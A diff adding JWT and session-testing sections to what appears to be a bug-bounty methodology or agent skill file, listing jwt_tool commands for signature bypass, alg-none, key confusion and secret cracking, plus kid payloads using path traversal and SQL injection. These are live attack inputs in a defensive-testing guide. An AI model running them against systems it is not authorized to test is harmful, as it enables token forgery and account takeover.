@@ -161,6 +161,52 @@ JWT/OIDC failures often enable token forgery, token confusion, cross-service acc
 - Use `jwt_tool` to mint a token under a key you control once you find an
   acceptance path (kid/jku/x5u/jwk), then replay via `repeat_request`.
 
+## Probe → signal (JWT)
+
+Decode first: `jwt_tool <token>` (header `alg`, `kid`, `jku`, `x5u`, claims, `exp`).
+
+| Probe | Command / change | Vulnerable signal |
+|---|---|---|
+| Signature not verified | change a claim, keep the signature: `jwt_tool <t> -T` | accepted |
+| `alg: none` | `jwt_tool <t> -X a` | accepted |
+| Weak HMAC secret | `jwt_tool <t> -C -d /opt/wordlists/passwords/jwt-secrets.txt` or `john --format=HMAC-SHA256` | secret recovered → forge any user |
+| RS→HS key confusion | `jwt_tool <t> -X k -pk public.pem` (public key from `/jwks.json`, `/.well-known/jwks.json`, TLS cert) | HS256 token signed with the public key accepted |
+| `kid` injection | `kid: ../../../../dev/null` (sign with empty key), `kid: x' UNION SELECT 'secret'--` | accepted / SQLi |
+| `jku`/`x5u` | point to your JWKS (`jwt_tool -X s`) | server fetches your key → forged token accepted |
+| Embedded `jwk` | `jwt_tool <t> -X i` | self-signed token accepted |
+| Claims | `exp` far past, missing `aud`/`iss` checks, token from another app/tenant | accepted |
+| Revocation | use token after logout / password change | still valid |
+
+## Probe → signal (sessions and login)
+
+| Probe | Vulnerable signal |
+|---|---|
+| Session id unchanged across login | fixation |
+| Session/cookie valid after logout or password reset | no invalidation |
+| Login response differs for valid vs invalid usernames (message, timing, status) | enumeration (usually low) |
+| Login/OTP endpoints accept unlimited attempts | brute-force path (prove with a bounded sample — `weak_password_detection`) |
+| Alternate login paths (mobile API, SSO, magic link, legacy) | weaker checks (`mfa_bypass`) |
+| Response manipulation on login (`success:false`→`true`) | only counts if subsequent API calls succeed |
+
+## Real-world patterns
+
+`search_disclosed_reports(query="jwt <issue>")`, `query="session not invalidated"`, `vuln_class="authentication"`:
+
+- HackerOne #745324 — account takeover via a leaked session cookie ($20,000).
+- Snapchat #921780 — any user could log in as another through OTP login/logout endpoints.
+- Flickr #1342088 — account takeover through the AWS Cognito API.
+- Slack #737140 — mass session theft via request smuggling.
+
+## Proof standard (Baz)
+
+- Forged/altered token and an authenticated request returning a **different** account's data (your second account), with the original token as baseline.
+- For secret cracking: the recovered secret's first/last characters only, and a forged token for your own second account.
+
+## Triage reality
+
+- Low/informative: tokens without `exp` but revoked server-side, long-lived sessions alone, username enumeration on login.
+- Critical: signature bypass, cracked secret, key confusion, forging another user's session.
+
 ## Summary
 
 Verification must bind the token to the correct issuer, audience, key, and client context on every acceptance path. Any missing binding enables forgery or confusion.
